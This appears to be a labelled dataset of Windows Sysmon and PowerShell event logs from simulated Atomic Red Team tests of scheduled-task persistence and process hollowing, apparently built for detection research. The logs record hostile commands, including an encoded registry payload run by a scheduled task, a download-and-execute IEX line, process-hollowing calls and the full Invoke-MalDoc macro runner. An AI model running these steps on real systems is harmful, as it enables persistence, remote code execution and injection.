+ParentProcessGuid: {6f6dba56-41b7-66d6-4c79-2a0000001700}
+ParentProcessId: 7560
+ParentImage: C:\Windows\System32\cmd.exe
+ParentCommandLine: ""C:\Windows\system32\cmd.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",0e8e8b6f73d83da10d7be54de77d6493ce9773213c553328a860c36c78c5a8fc,2024-09-04T02:46:03.4959573Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:16,T1053.005,Atomic Test #7 - Scheduled Task Executing Base64 Encoded Commands From Registry,Log4,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,440094,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:45:41 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:45:41.320
+ProcessGuid: {6f6dba56-c9d5-66d7-b11e-2d0000001700}
+ProcessId: 5384
+Image: C:\Windows\System32\schtasks.exe
+FileVersion: 10.0.19041.3636 (WinBuild.160101.0800)
+Description: Task Scheduler Configuration Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: schtasks.exe
+CommandLine: ""C:\Windows\system32\schtasks.exe"" /Create /F /TN ATOMIC-T1053.005 /TR ""cmd /c start /min '' powershell.exe -Command \""IEX([System.Text.Encoding]::ASCII.GetString([System.Convert]::FromBase64String((Get-ItemProperty -Path HKCU:\\SOFTWARE\\ATOMIC-T1053.005).test)))\"""" /sc daily /st 15:15
+CurrentDirectory: E:\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=FCE60EBC7EBCC8B09D5821338391D800E7B37591,MD5=D4DA03B7BB20B7E4F1B762A365D4DD4F,SHA256=9A80453518078BADF0679B0CF30F50A83163E5264A2665C6052CC27F168C50F2,IMPHASH=ECCE05491F2E8F279F4790BCB1318C05
+ParentProcessGuid: {6f6dba56-c92c-66d7-881d-2d0000001700}
+ParentProcessId: 10628
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",a1e88228d7cc472dab9a697844379e6cc8ba9e57fd419bd1e0f67b8765cc6fc8,2024-09-04T02:45:41.3291768Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:17,T1053.005,Atomic Test #7 - Scheduled Task Executing Base64 Encoded Commands From Registry,Log5,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,453729,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/04/2024 10:47:51 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-04 02:47:51.950
+ProcessGuid: {6f6dba56-ca57-66d7-a01f-2d0000001700}
+ProcessId: 109764
+Image: C:\Windows\System32\reg.exe
+FileVersion: 10.0.19041.1 (WinBuild.160101.0800)
+Description: Registry Console Tool
+Product: Microsoft® Windows® Operating System
+Company: Microsoft Corporation
+OriginalFileName: reg.exe
+CommandLine: ""C:\Windows\system32\reg.exe"" add HKCU\SOFTWARE\ATOMIC-T1053.005 /v test /t REG_SZ /d cGluZyAxMjcuMC4wLjE= /f
+CurrentDirectory: E:\Experiment\Windows-Hacker-Attack-Program\caldera\T1053.005-Scheduled-Task\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C0DB341DEFA8EF40C03ED769A9001D600E0F4DAE,MD5=227F63E1D9008B36BDBCC4B397780BE4,SHA256=C0E25B1F9B22DE445298C1E96DDFCEAD265CA030FA6626F61A4A4786CC4A3B7D,IMPHASH=BE482BE427FE212CFEF2CDA0E61F19AC
+ParentProcessGuid: {6f6dba56-c92c-66d7-881d-2d0000001700}
+ParentProcessId: 10628
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+Collapse
+host = DESKTOP-43B3OH1source = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",d16099e04d197ba1ee5cc0c8fb7730af540178e98e60dd15c12582195fa42960,2024-09-04T02:47:51.9531299Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005.evtx,0.3629455,False
+T1053_005_malicious_logs(GT).txt:19,T1053.005,Atomic Test #8 - Import XML Schedule Task with Hidden Attribute,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3102,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:28:08 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-CimMethod -ClassName PS_ScheduledTask -NameSpace ""Root\Microsoft\Windows\TaskScheduler"" -MethodName ""RegisterByXml"" -Arguments @{ Force = $true; Xml =$xml; }
+
+ScriptBlock ID: b94170a2-5031-4a8f-9ec7-bdcb012ceb35
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",e60f708df71318ee4c22b3b110283cb39fd249688dda4b2c00ad2f641947a3fa,2024-10-02T03:28:08.5112408Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:21,T1053.005,Atomic Test #9 - PowerShell Modify A Scheduled Task,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3118,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:28:37 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+$NewAction = New-ScheduledTaskAction -Execute ""Notepad.exe""
+
+ScriptBlock ID: 7ca7f3b4-11b9-4133-99ad-151abce27519
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",57d7ca827939f9c02e1246d0674076ab76ec66a6ef9e9f9c4327c3466d74dce2,2024-10-02T03:28:37.2791814Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:22,T1053.005,Atomic Test #9 - PowerShell Modify A Scheduled Task,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3106,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:28:37 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+$Action = New-ScheduledTaskAction -Execute ""cmd.exe""
+
+ScriptBlock ID: bb81990b-5c1d-4cf1-8f14-2d6168d8e90a
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",a4bf122656a5495ac5d27591ab0c84ba778d370f8c2206129c0bf2f6f5aa94ef,2024-10-02T03:28:37.1759332Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1053_005_malicious_logs(GT).txt:23,T1053.005,Atomic Test #9 - PowerShell Modify A Scheduled Task,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1053_005_malicious_logs(GT).txt,3116,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 11:28:37 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Register-ScheduledTask AtomicTaskModifed -InputObject $object
+
+ScriptBlock ID: f9ebe8e7-208c-45fb-84f9-645a76349914
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1053.005\T1053_005_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",6a379c8b937eb2b7ff38e1c5a6908c9f2858c822aaf1abea0859e7eb56c5c1d2,2024-10-02T03:28:37.2539992Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1053.005\T1053_005_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:1,T1055.012,Atomic Test #1 - Process Hollowing using PowerShell,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2712,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:44:16 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Start-Hollow -Sponsor ""C:\Windows\System32\notepad.exe"" -Hollow ""C:\Windows\System32\cmd.exe"" -ParentPID $ppid -Verbose
+
+ScriptBlock ID: a478c78a-11b6-44ab-92af-8b4265c29738
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",e0ee4c4d8aad96166e0d13cf45cd2c74c981baf89aa591ee2ce0658a6d40eb88,2024-10-02T02:44:16.4225757Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:2,T1055.012,Atomic Test #1 - Process Hollowing using PowerShell,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2710,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:44:16 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+$ppid=Get-Process explorer | select -expand id
+
+ScriptBlock ID: cbc61b9f-f576-4b99-aa91-36fa83444f83
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",0ac163a5eeef658c890ce01897eac2de1932f3299c056505b66ff37aee466bca,2024-10-02T02:44:16.4013177Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:4,T1055.012,Atomic Test #2 - RunPE via VBA,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2722,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:44:54 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+Invoke-MalDoc -macroFile ""E:\T1055.012-macrocode.txt"" -officeProduct ""Word"" -sub ""Exploit""
+
+ScriptBlock ID: 1ee1e75a-3164-47b9-be6f-2e9368fd6f30
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",8160566bf05bc517bb78f2a1a7eb5ee4263bce499a26c0c6eeb086714e44df3e,2024-10-02T02:44:54.2561975Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:5,T1055.012,Atomic Test #2 - RunPE via VBA,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2720,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:44:54 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+function Invoke-MalDoc {
+    <#
+    .SYNOPSIS
+    A module to programatically execute Microsoft Word and Excel Documents containing macros.
+
+    .DESCRIPTION
+    A module to programatically execute Microsoft Word and Excel Documents containing macros. The module will temporarily add a registry key to allow PowerShell to interact with VBA.
+    .PARAMETER macroCode
+    [Required] The VBA code to be executed. By default, this macro code will be wrapped in a sub routine, called ""Test"" by default. If you don't want your macro code to be wrapped in a subroutine use the `-noWrap` flag. To specify the subroutine name use the `-sub` parameter.
+    .PARAMETER macroFile
+    [Required] A file containing the VBA code to be executed. To specify the subroutine name to be called use the `-sub` parameter.
+    .PARAMETER officeVersion
+    [Optional] The Microsoft Office version to use for executing the document. e.g. ""16.0"". The version will be determined Programmatically if not specified.
+    .PARAMETER officeProduct
+    [Required] The Microsoft Office application in which to create and execute the macro, either ""Word"" or ""Excel"".
+    .PARAMETER sub
+    [Optional] The name of the subroutine in the macro code to call for execution. Also the name of the subroutine to wrap the supplied `macroCode` in if `noWrap` is not specified.
+    .PARAMETER noWrap
+    [Optional] A switch that specifies that the supplied `macroCode` should be used as-is and not wrapped in a subroutine.
+    
+    .EXAMPLE
+    C:\PS> Invoke-Maldoc -macroCode ""MsgBox `""Hello`"""" -officeProduct ""Word""
+    -----------
+    Create a macro enabled Microsoft Word Document. The macro code `MsgBox ""Hello""` will be wrapped inside of a subroutine call ""Test"" and then executed.
+    
+    .EXAMPLE
+    C:\PS> $macroCode = Get-Content path/to/macro.txt -Raw
+    C:\PS> Invoke-Maldoc -macroCode $macroCode -officeProduct ""Word""
+    -----------
+    Create a macro enabled Microsoft Word Document. The macro code read from `path/to/macro.txt` will be wrapped inside of a subroutine call ""Test"" and then executed.
+    
+    .EXAMPLE
+    C:\PS> Invoke-Maldoc -macroCode ""MsgBox `""Hello`"""" -officeProduct ""Excel"" -sub ""DoIt""
+    -----------
+    Create a macro enabled Microsoft Excel Document. The macro code `MsgBox ""Hello""` will be wrapped inside of a subroutine call ""DoIt"" and then executed.
+
+    .EXAMPLE
+    C:\PS> Invoke-Maldoc -macroCode ""Sub Exec()`nMsgBox `""Hello`""`nEnd Sub"" -officeProduct ""Word"" -noWrap -sub ""Exec""
+    -----------
+    Create a macro enabled Microsoft Word Document. The macroCode will be unmodified (i.e. not wrapped insided a subroutine) and the ""Exec"" subroutine will be executed.
+
+    .EXAMPLE
+    C:\PS> Invoke-Maldoc -macroFile ""C:\AtomicRedTeam\atomics\T1003\src\macro.txt"" -officeProduct ""Word"" -sub ""DoIt""
+    -----------
+    Create a macro enabled Microsoft Word Document. The macroCode will be read from the specified file and the ""DoIt"" subroutine will be executed.
+
+#>
+
+    Param(
+        [Parameter(Position = 0, Mandatory = $True, ParameterSetName = ""code"")]
+        [String]$macroCode,
+
+        [Parameter(Position = 0, Mandatory = $True, ParameterSetName = ""file"")]
+        [String]$macroFile,
+
+        [Parameter(Position = 1, Mandatory = $False)]
+        [String]$officeVersion,
+
+        [Parameter(Position = 2, Mandatory = $True)]
+        [ValidateSet(""Word"", ""Excel"")]
+        [String]$officeProduct,
+
+        [Parameter(Position = 3, Mandatory = $false)]
+        [String]$sub = ""Test"",
+
+        [Parameter(Position = 4, Mandatory = $false, ParameterSetName = ""code"")]
+        [switch]$noWrap
+    )
+
+    $app = New-Object -ComObject ""$officeProduct.Application""
+    if (-not $officeVersion) { $officeVersion = $app.Version } 
+    $Key = ""HKCU:\Software\Microsoft\Office\$officeVersion\$officeProduct\Security\""
+    if (-not (Test-Path $key)) { New-Item $Key }
+    Set-ItemProperty -Path $Key -Name 'AccessVBOM' -Value 1
+
+    if ($macroFile) {
+        $macroCode = Get-Content $macroFile -Raw
+    }
+    elseif (-not $noWrap) {
+        $macroCode = ""Sub $sub()`n"" + $macroCode + ""`nEnd Sub""
+    }
+
+    if ($officeProduct -eq ""Word"") {
+        $doc = $app.Documents.Add()
+    }
+    else {
+        $doc = $app.Workbooks.Add()
+    }
+    $comp = $doc.VBProject.VBComponents.Add(1)
+    $comp.CodeModule.AddFromString($macroCode)
+    $app.Run($sub)
+    $doc.Close(0)
+    $app.Quit()
+    [System.Runtime.InteropServices.Marshal]::ReleaseComObject($comp) | Out-Null
+    [System.Runtime.InteropServices.Marshal]::ReleaseComObject($doc) | Out-Null
+    [System.Runtime.InteropServices.Marshal]::ReleaseComObject($app) | Out-Null
+    [System.GC]::Collect()
+    [System.GC]::WaitForPendingFinalizers()
+    Remove-ItemProperty -Path ""HKCU:\Software\Microsoft\Office\$officeVersion\$officeProduct\Security\"" -Name 'AccessVBOM' -ErrorAction Ignore
+}
+
+ScriptBlock ID: deaf3bd3-4cae-4959-b8b6-cf027e43528f
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",370a555986c77e0ea590b99e60e30ed8671f472339e7b6ba3b8c50e1c3e705c3,2024-10-02T02:44:54.2416064Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:6,T1055.012,Atomic Test #2 - RunPE via VBA,Log3,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2719,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:44:53 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+IEX (iwr ""https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1"" -UseBasicParsing) 
+
+ScriptBlock ID: bbaf21c5-3b65-40a7-a57d-d11978895f72
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",1bbe12c67ab4883d400f3c7b18af2f83470cf05d23ff7f85973ab9a14ef09dee,2024-10-02T02:44:53.8030154Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:7,T1055.012,Atomic Test #2 - RunPE via VBA,Log4,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2717,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:44:53 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+ScriptBlock ID: 603a1ae0-928b-473c-ad09-59dcb2aa0526
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",90cabaf1136d905e81085953ef6cf5a38cb1ed228031fd5489146cc2058ea952,2024-10-02T02:44:53.7704181Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:9,T1055.012,Atomic Test #3 - Process Hollowing in Go using CreateProcessW WinAPI,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,279629,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:34:11 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:34:11.404
+ProcessGuid: {6f6dba56-3d63-66d6-5671-2a0000001700}
+ProcessId: 107448
+Image: E:\Download\CreateProcess.exe
+FileVersion: -
+Description: -
+Product: -
+Company: -
+OriginalFileName: -
+CommandLine: ""E:\Download\CreateProcess.exe"" -program C:\Windows\System32\werfault.exe -debug
+CurrentDirectory: E:\Download\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=129BA20A22F573576B5F208F68F3E917C3E4C2EE,MD5=38C326844D3DAEC69CE059D225B50243,SHA256=0527815730C76A7FBF5F109199E24F1215E59275581861D3EE904A5A6ECF1B65,IMPHASH=4F2F006E2ECF7172AD368F8289DC96C1
+ParentProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ParentProcessId: 2364
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1055.012\T1055_012.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",59b40512ce6ef21f3050c40e6fc960dcf9c0df4a25e520aa690e33bef7bd6cb3,2024-09-02T22:34:11.4154819Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012.evtx,0.36584732,True
+T1055_012_malicious_logs(GT).txt:10,T1055.012,Atomic Test #3 - Process Hollowing in Go using CreateProcessW WinAPI,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2724,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:46:11 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+E:\CreateProcess.exe -program ""C:\Windows\System32\werfault.exe"" -debug
+
+ScriptBlock ID: 0be741c2-b497-4e85-9b47-b0f33feb059b
+路径: 
+Collapse
+host = DESKTOP-J7QIHDKsource = C:\Users\nus\Desktop\TTP_logs\15ttp_logs_2_with_powershell\T1055.012\T1055_012_powershell.evtxsourcetype = WinEventLog:Microsoft-Windows-PowerShell/Operational",0a6e179de399ec98e153bab12d3c247723935f4cf43783ae5aaf510a2a599cfb,2024-10-02T02:46:11.5101119Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012_powershell.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:12,T1055.012,Atomic Test #4 - Process Hollowing in Go using CreateProcessW and CreatePipe WinAPIs,Log1,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,291375,1,Microsoft-Windows-Sysmon/Operational,DESKTOP-43B3OH1,Microsoft-Windows-Sysmon,09/03/2024 06:35:40 AM,"Process Create:
+RuleName: -
+UtcTime: 2024-09-02 22:35:40.845
+ProcessGuid: {6f6dba56-3dbc-66d6-0d72-2a0000001700}
+ProcessId: 105276
+Image: E:\Download\CreateProcessWithPipe.exe
+FileVersion: -
+Description: -
+Product: -
+Company: -
+OriginalFileName: -
+CommandLine: ""E:\Download\CreateProcessWithPipe.exe"" -program C:\Windows\System32\werfault.exe -debug
+CurrentDirectory: E:\Download\
+User: DESKTOP-43B3OH1\xcy
+LogonGuid: {6f6dba56-34a7-66d6-0a51-0c2102000000}
+LogonId: 0x2210C510A
+TerminalSessionId: 2
+IntegrityLevel: High
+Hashes: SHA1=C18903E4600E451CD655008BBD212BB43008105D,MD5=A6956DDA985B7423635F75CF52986771,SHA256=6B21770B42B2071BDB72043FDA50BF94B70011D9CFC8BA1696EA979360610B69,IMPHASH=4F2F006E2ECF7172AD368F8289DC96C1
+ParentProcessGuid: {6f6dba56-35e9-66d6-d863-2a0000001700}
+ParentProcessId: 2364
+ParentImage: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+ParentCommandLine: ""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"" 
+ParentUser: DESKTOP-43B3OH1\xcy
+折叠
+host = DESKTOP-43B3OH1source = E:\Download\15ttp_logs_2\T1055.012\T1055_012.evtxsourcetype = WinEventLog:Microsoft-Windows-Sysmon/Operational",0ce8c86db028e1b983bcb475ecbb8842372503133f88a6033b25a39ddd2e19d0,2024-09-02T22:35:40.8595039Z,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\ttp_logs\T1055.012\T1055_012.evtx,0.3658341,True
+T1055_012_malicious_logs(GT).txt:13,T1055.012,Atomic Test #4 - Process Hollowing in Go using CreateProcessW and CreatePipe WinAPIs,Log2,C:\Users\Win11Pro\Documents\18_kdt_팀프로젝트_6차~1214\out_data\Simulated-Atomic-Test-with-Ground-Truth\TTP_malicious_logs(Ground-Truth)\T1055_012_malicious_logs(GT).txt,2726,4104,Microsoft-Windows-PowerShell/Operational,DESKTOP-J7QIHDK,Microsoft-Windows-PowerShell,10/02/2024 10:46:36 AM,"正在创建 Scriptblock 文本(已完成 1，共 1):
+E:\CreateProcessWithPipe.exe -program ""C:\Windows\System32\werfault.exe"" -debug
+
+ScriptBlock ID: 5a71e18a-b1b5-4e05-8bc1-4755f89ce9fe
+路径: 
+Collapse
